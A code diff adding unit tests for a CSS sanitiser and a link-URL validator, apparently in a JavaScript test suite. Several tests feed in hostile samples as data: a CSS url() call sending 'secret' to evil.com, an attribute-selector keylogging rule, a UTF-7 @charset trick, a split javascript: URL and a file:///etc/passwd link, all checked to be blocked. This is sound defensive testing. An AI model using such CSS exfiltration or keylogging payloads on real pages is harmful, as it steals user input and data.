@@ -23,6 +23,23 @@ describe("sanitizeCSS", () => {
     const safe = "body { color: red; background: #000; font-size: 14px; }";
     expect(sanitizeCSS(safe)).toBe(safe);
   });
+
+  it("blocks url() data exfiltration via http/https", () => {
+    const result = sanitizeCSS("div { background: url(https://evil.com/?data=secret) }");
+    expect(result).not.toContain("https://evil.com");
+  });
+
+  it("blocks @charset manipulation", () => {
+    expect(sanitizeCSS("@charset 'UTF-7'; body { color: red }")).not.toContain("@charset");
+  });
+
+  it("blocks input attribute selector keylogging", () => {
+    expect(sanitizeCSS("input[value^='a'] { background: url(log?a) }")).not.toContain("input[");
+  });
+
+  it("strips HTML tags from CSS", () => {
+    expect(sanitizeCSS("body { color: red } <div>injected</div>")).not.toContain("<div>");
+  });
 });
 
 describe("validateGAId", () => {
@@ -77,5 +94,47 @@ describe("validateLinkUrl", () => {
   it("rejects invalid URLs", () => {
     expect(validateLinkUrl("not-a-url")).toBe(false);
     expect(validateLinkUrl("")).toBe(false);
+  });
+});
+
+describe("sanitizeCSS edge cases", () => {
+  it("handles nested injection attempts", () => {
+    expect(sanitizeCSS("body { background: url(javas\ncript:alert(1)) }")).not.toContain("javascript");
+  });
+
+  it("handles empty input", () => {
+    expect(sanitizeCSS("")).toBe("");
+  });
+
+  it("handles very long input", () => {
+    const longCSS = "body { color: red; } ".repeat(1000);
+    expect(() => sanitizeCSS(longCSS)).not.toThrow();
+  });
+
+  it("preserves valid CSS with special characters", () => {
+    const css = "body { font-family: 'Helvetica Neue', sans-serif; }";
+    expect(sanitizeCSS(css)).toContain("Helvetica Neue");
+  });
+});
+
+describe("validateLinkUrl edge cases", () => {
+  it("rejects ftp protocol", () => {
+    expect(validateLinkUrl("ftp://files.example.com")).toBe(false);
+  });
+
+  it("rejects file protocol", () => {
+    expect(validateLinkUrl("file:///etc/passwd")).toBe(false);
+  });
+
+  it("accepts URLs with fragments", () => {
+    expect(validateLinkUrl("https://example.com#section")).toBe(true);
+  });
+
+  it("accepts URLs with ports", () => {
+    expect(validateLinkUrl("https://example.com:8080/path")).toBe(true);
+  });
+
+  it("rejects blob protocol", () => {
+    expect(validateLinkUrl("blob:https://example.com/uuid")).toBe(false);
   });
 });
